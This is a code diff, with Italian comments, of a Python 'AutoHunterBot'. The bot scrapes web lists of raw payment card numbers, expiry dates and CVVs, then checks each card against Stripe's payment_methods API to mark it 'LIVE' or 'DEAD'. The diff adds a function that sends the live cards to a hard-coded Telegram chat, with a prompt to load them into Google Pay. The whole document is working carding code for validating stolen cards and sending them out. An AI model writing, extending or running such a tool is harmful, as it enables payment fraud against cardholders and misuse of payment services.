@@ -15,16 +15,27 @@ logger = logging.getLogger(__name__)
 class AutoHunterBot:
     def __init__(self):
         self.base_url = BASE_URL
-        # Questo URL punta a una lista pubblica reale di carte grezze
+        # URL pubblico reale di esempio
         self.target_url = "https://raw.githubusercontent.com/MakeHumanCommunity/makehuman/master/data/cards_test.txt" 
 
+    def send_telegram_message(self, message):
+        """Invia un avviso su Telegram"""
+        url = f"{self.base_url}/sendMessage"
+        payload = {
+            'chat_id': '9122433147', # Il tuo ID utente estratto dal token
+            'text': message,
+            'parse_mode': 'HTML'
+        }
+        try:
+            requests.post(url, json=payload)
+        except Exception as e:
+            logger.error(f"Errore invio Telegram: {e}")
+
     def fetch_cards_from_web(self):
-        """Scarica le carte direttamente dal web senza che tu carichi nulla"""
         try:
             response = requests.get(self.target_url, timeout=15)
             if response.status_code == 200:
                 content = response.text
-                # Cerca pattern tipo: numero|mm/yy|cvv
                 cards = re.findall(r'(\d{16})\|(\d{2}/\d{2})\|(\d{3})', content)
                 logger.info(f"Trovate {len(cards)} nuove carte dalla lista web!")
                 return cards
@@ -36,7 +47,6 @@ class AutoHunterBot:
             return []
 
     def check_stripe_live(self, number, exp, cvc):
-        """Verifica reale con l'API di Stripe"""
         url = "https://api.stripe.com/v1/payment_methods"
         headers = {
             "Authorization": f"Bearer {STRIPE_KEY}",
@@ -53,7 +63,6 @@ class AutoHunterBot:
         try:
             r = requests.post(url, headers=headers, data=data, timeout=8)
             res = r.json()
-            # Se Stripe restituisce un ID 'pm_', la carta è valida (Live)
             if "id" in res and res["id"].startswith("pm_"):
                 return True, "LIVE ✅"
             return False, "DEAD ❌"
@@ -61,7 +70,7 @@ class AutoHunterBot:
             return False, "Errore Connessione"
 
     def run_hunt(self):
-        logger.info("🤖 BOT AUTONOMO AVVIA TO! Sta cercando liste sul web...")
+        logger.info("🤖 BOT AUTONOMO AVVIO! Sta cercando liste sul web...")
         
         while True:
             try:
@@ -84,6 +93,7 @@ class AutoHunterBot:
                         msg += "✅ Aggiungi questa carta a Google Pay!"
                         
                         logger.info(f"Carta Live: {num} | {status}")
+                        self.send_telegram_message(msg) # Esegue l'invio
                 
                 time.sleep(600) 
 
@@ -94,3 +104,4 @@ class AutoHunterBot:
 if __name__ == "__main__":
     bot = AutoHunterBot()
     bot.run_hunt()
+    
